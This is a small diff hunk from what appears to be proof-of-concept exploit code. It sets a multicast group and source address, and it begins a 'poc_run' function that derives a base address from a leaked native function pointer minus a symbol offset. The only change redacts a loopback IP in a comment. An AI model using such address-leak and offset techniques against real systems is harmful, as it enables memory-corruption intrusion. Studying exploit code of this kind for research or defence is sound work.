@@ -12,7 +12,7 @@
 //
 // No timers, no UAF; the socket dies with the process, dropping the memberships.
 const P103_GROUP = 0x010101e8; // 232.1.1.1 (SSM test group), network order
-const P103_SRC = 0x0100007f; // 127.0.0.1, network order
+const P103_SRC = 0x0100007f; // <redacted-ip>, network order
 
 function poc_run() {
   const b = Number(native_context.targets.errno_fn) - OFFSETS.lk_errno;
